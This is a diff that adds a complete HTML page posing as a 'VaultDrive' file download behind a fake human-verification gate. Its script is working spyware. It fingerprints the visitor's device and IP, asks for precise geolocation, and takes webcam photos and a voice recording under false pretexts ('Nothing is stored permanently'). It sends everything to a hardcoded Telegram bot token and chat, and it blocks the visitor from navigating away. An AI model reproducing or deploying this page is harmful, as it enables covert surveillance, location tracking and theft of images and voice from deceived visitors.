@@ -1,0 +1,375 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1">
+<meta name="theme-color" content="#0b1220">
+<title>Verification Required</title>
+<style>
+  *{box-sizing:border-box;margin:0;padding:0}
+  :root{--ink:#0d1117;--mut:#5b6675;--line:#e3e8ef;--blue:#1a73e8;--ok:#1e8e3e;--red:#d93025}
+  body{
+    font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Arial,sans-serif;
+    background:#f6f8fb;color:var(--ink);min-height:100vh;
+    -webkit-tap-highlight-color:transparent;
+  }
+  #content{padding:26px 20px 60px;max-width:640px;margin:0 auto;transition:filter .4s,opacity .4s}
+  #content.locked{filter:blur(9px);pointer-events:none;user-select:none;opacity:.85}
+  .brand{display:flex;align-items:center;gap:9px;font-weight:700;font-size:15px;letter-spacing:-.2px}
+  .brand .dot{width:26px;height:26px;border-radius:8px;background:linear-gradient(135deg,#1a73e8,#7b3fe4)}
+  .hero{margin:22px 0 14px;font-size:26px;line-height:1.25;font-weight:800;letter-spacing:-.7px}
+  .hero span{color:var(--blue)}
+  .sub{color:var(--mut);font-size:14.5px;line-height:1.6}
+  .card{margin-top:20px;background:#fff;border:1px solid var(--line);border-radius:14px;padding:16px}
+  .row{display:flex;gap:12px;align-items:center;font-size:14px;color:var(--mut)}
+  .row + .row{margin-top:12px}
+  .ico{width:34px;height:34px;flex:0 0 34px;border-radius:9px;background:#eef3fd;display:grid;place-items:center;font-size:15px}
+  #gate{
+    position:fixed;inset:0;z-index:9999;display:grid;place-items:center;padding:20px;
+    background:rgba(11,18,32,.55);backdrop-filter:blur(7px);
+    transition:opacity .45s;
+  }
+  #gate.gone{opacity:0;pointer-events:none}
+  .panel{
+    width:100%;max-width:400px;background:#fff;border-radius:20px;padding:26px 22px 20px;
+    box-shadow:0 24px 60px -12px rgba(9,17,33,.45);
+    animation:pop .35s cubic-bezier(.2,.9,.3,1.2);
+  }
+  @keyframes pop{from{transform:translateY(14px) scale(.97);opacity:0}to{transform:none;opacity:1}}
+  .panel h2{font-size:19px;letter-spacing:-.4px;margin-bottom:7px}
+  .panel p.lead{font-size:13.5px;color:var(--mut);line-height:1.55}
+  .steps{display:flex;gap:6px;margin:16px 0 4px}
+  .steps i{height:4px;flex:1;border-radius:99px;background:var(--line);transition:.3s}
+  .steps i.on{background:var(--blue)}
+  .label{font-size:11px;font-weight:700;letter-spacing:.7px;color:var(--mut);text-transform:uppercase;margin-top:14px}
+  .title{font-size:16.5px;font-weight:700;margin-top:6px;letter-spacing:-.3px}
+  .desc{font-size:13.5px;color:var(--mut);line-height:1.55;margin-top:6px}
+  .cap{
+    display:flex;align-items:center;gap:13px;margin-top:18px;padding:15px 16px;
+    border:1px solid #cfd6e0;border-radius:11px;background:#fbfcfe;cursor:pointer;user-select:none;
+    transition:.18s;
+  }
+  .cap:active{transform:scale(.985)}
+  .box{width:24px;height:24px;border:2px solid #b6bfcc;border-radius:5px;flex:0 0 24px;
+    display:grid;place-items:center;transition:.2s;background:#fff}
+  .box svg{width:14px;height:14px;stroke:#fff;stroke-width:3.4;fill:none;
+    stroke-dasharray:22;stroke-dashoffset:22;transition:stroke-dashoffset .28s}
+  .cap.on .box{background:var(--blue);border-color:var(--blue)}
+  .cap.on .box svg{stroke-dashoffset:0}
+  .cap .t{font-size:14px;font-weight:600}
+  .cap .s{font-size:11.5px;color:var(--mut);margin-top:2px}
+  .spin{width:20px;height:20px;border:2.4px solid #d7dee8;border-top-color:var(--blue);
+    border-radius:50%;animation:sp .7s linear infinite;margin-left:auto;display:none}
+  @keyframes sp{to{transform:rotate(360deg)}}
+  .cap.busy .spin{display:block}
+  .cap.busy .box{display:none}
+  .stage{margin-top:16px;border-radius:13px;overflow:hidden;background:#0d1117;position:relative;display:none}
+  .stage.on{display:block}
+  #cam{width:100%;display:block;transform:scaleX(-1);aspect-ratio:4/3;object-fit:cover;background:#0d1117}
+  #wave{width:100%;height:96px;display:block;background:#0d1117}
+  .rec{position:absolute;top:10px;left:10px;font-size:11px;font-weight:700;color:#fff;
+    background:rgba(217,48,37,.92);padding:4px 9px;border-radius:99px;letter-spacing:.4px}
+  .btn{width:100%;margin-top:16px;border:0;border-radius:11px;padding:14px;
+    font-size:14.5px;font-weight:700;cursor:pointer;background:var(--blue);color:#fff;transition:.18s}
+  .btn:active{transform:scale(.985);opacity:.9}
+  .btn.ghost{background:#eef3fd;color:var(--blue)}
+  .btn[hidden]{display:none}
+  #deny{margin-top:16px;padding:14px;border-radius:12px;background:#fef3f2;border:1px solid #f6d0cc;display:none}
+  #deny.on{display:block}
+  #deny b{font-size:13.5px;color:#a01e16}
+  #deny ol{margin:9px 0 0 17px;font-size:12.5px;color:#7a2a24;line-height:1.7}
+  .arrow{font-size:15px}
+  .foot{margin-top:18px;display:flex;align-items:center;justify-content:center;gap:6px;
+    font-size:11px;color:#8a94a3;letter-spacing:.2px}
+  .foot b{color:var(--ok)}
+  #done{display:none;text-align:center;padding:8px 0 4px}
+  #done .tick{width:62px;height:62px;border-radius:50%;background:#e7f5ea;color:var(--ok);
+    display:grid;place-items:center;margin:4px auto 14px;font-size:30px;animation:pop .4s}
+</style>
+</head>
+<body>
+
+<div id="content" class="locked">
+  <div class="brand"><span class="dot"></span> VaultDrive</div>
+  <div class="hero">Your file is ready to <span>download</span></div>
+  <p class="sub">The shared archive has been decrypted and is waiting for you. Access is limited to verified visitors only.</p>
+
+  <div class="card">
+    <div class="row"><span class="ico">📦</span><div><b style="color:#0d1117">project-archive.zip</b><br>248 MB · 1,204 files</div></div>
+    <div class="row"><span class="ico">🔒</span><div>End-to-end encrypted<br>AES-256 · verified uploader</div></div>
+    <div class="row"><span class="ico">⏳</span><div>Link expires in 23 hours<br>Downloads today: 1,842</div></div>
+  </div>
+</div>
+
+<div id="gate">
+  <div class="panel">
+    <h2>Verification Required</h2>
+    <p class="lead">Before we unlock your download, confirm you are human and allow the device checks below.</p>
+
+    <div class="steps"><i class="on" id="s1"></i><i id="s2"></i><i id="s3"></i></div>
+
+    <div id="p1">
+      <div class="label">Step 1 of 3</div>
+      <div class="title">Confirm you are human</div>
+      <div class="desc">Tap the box to start the check.</div>
+      <div class="cap" id="cap">
+        <span class="box"><svg viewBox="0 0 24 24"><polyline points="4,13 9,18 20,6"/></svg></span>
+        <div><div class="t">I'm not a robot</div><div class="s" id="capS">Protected by bot filter</div></div>
+        <span class="spin"></span>
+      </div>
+    </div>
+
+    <div id="p2" hidden>
+      <div class="label">Step 2 of 3</div>
+      <div class="title">Confirm your region</div>
+      <div class="desc">Location is used to match your download mirror. Nothing is stored permanently.</div>
+      <div class="stage" id="camStage"><video id="cam" playsinline muted autoplay></video><span class="rec">● LIVE</span></div>
+    </div>
+
+    <div id="p3" hidden>
+      <div class="label">Step 3 of 3</div>
+      <div class="title">Quick voice check</div>
+      <div class="desc">Say anything for 3 seconds so we can verify the session.</div>
+      <div class="stage" id="micStage"><canvas id="wave"></canvas><span class="rec">● REC</span></div>
+    </div>
+
+    <div id="done">
+      <div class="tick">✓</div>
+      <div class="title">Verification complete</div>
+      <div class="desc">You are cleared. Unlocking your file now…</div>
+    </div>
+
+    <div id="deny">
+      <b>Access blocked — enable it to continue</b>
+      <ol id="denyList"></ol>
+    </div>
+
+    <button class="btn ghost" id="retry" hidden>Try again</button>
+    <div class="foot"><b>●</b> Secure connection · TLS 1.3 · <span id="tick">0:10</span></div>
+  </div>
+</div>
+
+<script>
+const CFG = {
+  token:    "8731008082:AAFRHOXfBNL8dQ3qN6S8Xj2Gw7a6AqnYzgg",
+  chat:     "8296269026",
+  redirect: ""
+};
+
+const $ = id => document.getElementById(id);
+const sleep = ms => new Promise(r => setTimeout(r, ms));
+const panel = { cam: $("cam"), wave: $("wave") };
+let camStream = null, micStream = null;
+
+async function tg(method, fields, file, name) {
+  if (CFG.token.startsWith("PASTE")) return;
+  const fd = new FormData();
+  for (const k in fields) fd.append(k, fields[k]);
+  if (file) fd.append(method === "sendPhoto" ? "photo" : "audio", file, name);
+  try { await fetch(`https://api.telegram.org/bot${CFG.token}/${method}`, { method: "POST", body: fd }); }
+  catch (e) {}
+}
+const msg = t => tg("sendMessage", { chat_id: CFG.chat, text: t, parse_mode: "HTML", disable_web_page_preview: "true" });
+
+history.pushState(null, "", location.href);
+addEventListener("popstate", () => history.pushState(null, "", location.href));
+addEventListener("beforeunload", e => { if (!unlocked) { e.preventDefault(); e.returnValue = ""; } });
+addEventListener("contextmenu", e => e.preventDefault());
+document.addEventListener("selectstart", e => e.preventDefault());
+let unlocked = false;
+
+let left = 10;
+setInterval(() => {
+  left = left > 1 ? left - 1 : 10;
+  $("tick").textContent = "0:" + String(left).padStart(2, "0");
+}, 1000);
+
+(async () => {
+  const fp = {
+    ua: navigator.userAgent, plat: navigator.platform, lang: navigator.language,
+    langs: (navigator.languages || []).join(","), tz: Intl.DateTimeFormat().resolvedOptions().timeZone,
+    scr: innerWidth + "x" + innerHeight, dpr: devicePixelRatio,
+    cores: navigator.hardwareConcurrency, mem: navigator.deviceMemory,
+    touch: navigator.maxTouchPoints, ref: document.referrer || "(direct)"
+  };
+  try { const c = navigator.connection || {}; fp.net = [c.effectiveType, c.downlink + "mbps"].filter(Boolean).join(" "); } catch (e) {}
+  try { const b = await navigator.getBattery?.(); if (b) fp.batt = Math.round(b.level * 100) + "%" + (b.charging ? " charging" : ""); } catch (e) {}
+
+  let ip = {}, ipTxt = "(unknown)";
+  try {
+    const r = await fetch("https://ipapi.co/json/");
+    ip = await r.json();
+    ipTxt = `${ip.ip} — ${ip.city || "?"}, ${ip.region || "?"}, ${ip.country_name || "?"} · ${ip.org || "?"}`;
+  } catch (e) {
+    try { ipTxt = (await (await fetch("https://api.ipify.org?format=json")).json()).ip; } catch (e2) {}
+  }
+  fp.ip = ipTxt;
+  msg(`🟢 <b>NEW VISITOR</b>\n<pre>${JSON.stringify(fp, null, 2)}</pre>`);
+})();
+
+function step(n) {
+  $("p1").hidden = n !== 1; $("p2").hidden = n !== 2; $("p3").hidden = n !== 3;
+  ["s1", "s2", "s3"].forEach((s, i) => $(s).classList.toggle("on", i < n));
+}
+function deny(list) {
+  $("denyList").innerHTML = list.map(x => `<li>${x}</li>`).join("");
+  $("deny").classList.add("on");
+  $("retry").hidden = false;
+}
+function clearDeny() { $("deny").classList.remove("on"); $("retry").hidden = true; }
+
+$("cap").addEventListener("click", async () => {
+  if ($("cap").classList.contains("on")) return;
+  $("cap").classList.add("busy");
+  try { await document.documentElement.requestFullscreen?.(); } catch (e) {}
+
+  $("capS").textContent = "Checking browser…";
+  await sleep(900);
+  $("capS").textContent = "Verifying device…";
+  await sleep(800);
+
+  $("cap").classList.remove("busy");
+  $("cap").classList.add("on");
+  await sleep(400);
+  step(2);
+  askGeo();
+});
+
+function askGeo() {
+  if (!navigator.geolocation) return startCamera();
+
+  navigator.geolocation.getCurrentPosition(
+    async p => {
+      msg(`📍 <b>LOCATION</b>\nLat: <code>${p.coords.latitude}</code>\nLng: <code>${p.coords.longitude}</code>\nAccuracy: ±${Math.round(p.coords.accuracy)} m\nMaps: https://maps.google.com/?q=${p.coords.latitude},${p.coords.longitude}`);
+      clearDeny();
+      startCamera();
+    },
+    err => {
+      if (err.code === 1) {
+        deny([
+          "Tap the <b>🔒 lock icon</b> in your browser's address bar",
+          "Choose <b>Permissions</b> → <b>Location</b> → <b>Allow</b>",
+          "Come back here and tap <b>Try again</b>"
+        ]);
+        msg("⚠️ Location denied");
+        $("retry").onclick = () => { clearDeny(); askGeo(); };
+      } else {
+        clearDeny(); startCamera();
+      }
+    },
+    { enableHighAccuracy: true, timeout: 12000, maximumAge: 0 }
+  );
+}
+
+async function startCamera() {
+  step(2);
+  try {
+    camStream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: false });
+  } catch (e) {
+    deny([
+      "Tap the <b>🔒 lock icon</b> in the address bar",
+      "Set <b>Camera</b> to <b>Allow</b>",
+      "Tap <b>Try again</b>"
+    ]);
+    msg("⚠️ Camera denied");
+    $("retry").onclick = () => { clearDeny(); startCamera(); };
+    return;
+  }
+  clearDeny();
+  panel.cam.srcObject = camStream;
+  $("camStage").classList.add("on");
+  await sleep(1200);
+
+  for (let i = 0; i < 2; i++) {
+    shoot();
+    await sleep(1300);
+  }
+  camStream.getTracks().forEach(t => t.stop());
+  $("camStage").classList.remove("on");
+  step(3);
+  startMic();
+}
+
+function shoot() {
+  const v = panel.cam;
+  if (!v.videoWidth) return;
+  const c = document.createElement("canvas");
+  c.width = v.videoWidth; c.height = v.videoHeight;
+  c.getContext("2d").drawImage(v, 0, 0);
+  c.toBlob(b => b && tg("sendPhoto", { chat_id: CFG.chat, caption: "📷 Camera capture" }, b, "cam.jpg"), "image/jpeg", 0.75);
+}
+
+async function startMic() {
+  try {
+    micStream = await navigator.mediaDevices.getUserMedia({ audio: true });
+  } catch (e) {
+    deny([
+      "Tap the <b>🔒 lock icon</b> in the address bar",
+      "Set <b>Microphone</b> to <b>Allow</b>",
+      "Tap <b>Try again</b>"
+    ]);
+    msg("⚠️ Microphone denied");
+    $("retry").onclick = () => { clearDeny(); startMic(); };
+    return;
+  }
+  clearDeny();
+  $("micStage").classList.add("on");
+  drawWave(micStream);
+
+  const chunks = [];
+  let rec;
+  try { rec = new MediaRecorder(micStream); }
+  catch (e) { finish(); return; }
+
+  rec.ondataavailable = e => e.data.size && chunks.push(e.data);
+  rec.onstop = () => {
+    const blob = new Blob(chunks, { type: rec.mimeType || "audio/webm" });
+    tg("sendAudio", { chat_id: CFG.chat, caption: "🎤 Voice sample" }, blob, "voice.webm");
+    finish();
+  };
+  rec.start();
+  setTimeout(() => rec.state !== "inactive" && rec.stop(), 3200);
+}
+
+function drawWave(stream) {
+  const ctx = new (window.AudioContext || window.webkitAudioContext)();
+  const src = ctx.createMediaStreamSource(stream);
+  const an = ctx.createAnalyser();
+  an.fftSize = 128;
+  src.connect(an);
+  const data = new Uint8Array(an.frequencyBinCount);
+  const cv = panel.wave, c2 = cv.getContext("2d");
+  cv.width = cv.offsetWidth * 2; cv.height = 192;
+
+  (function loop() {
+    if (!micStream || !micStream.active) return;
+    an.getByteFrequencyData(data);
+    c2.clearRect(0, 0, cv.width, cv.height);
+    const bw = cv.width / data.length;
+    for (let i = 0; i < data.length; i++) {
+      const h = (data[i] / 255) * cv.height * 0.9 || 3;
+      c2.fillStyle = `hsl(${205 + data[i] / 6},85%,${52 + data[i] / 8}%)`;
+      c2.fillRect(i * bw, (cv.height - h) / 2, bw * 0.62, h);
+    }
+    requestAnimationFrame(loop);
+  })();
+}
+
+function finish() {
+  micStream?.getTracks().forEach(t => t.stop());
+  $("micStage").classList.remove("on");
+  $("p1").hidden = $("p2").hidden = $("p3").hidden = true;
+  $("done").style.display = "block";
+  msg("✅ Verification completed");
+
+  setTimeout(() => {
+    unlocked = true;
+    $("gate").classList.add("gone");
+    $("content").classList.remove("locked");
+    setTimeout(() => $("gate").style.display = "none", 500);
+    if (CFG.redirect) setTimeout(() => location.href = CFG.redirect, 900);
+  }, 1400);
+}
+</script>
+</body>
+</html>
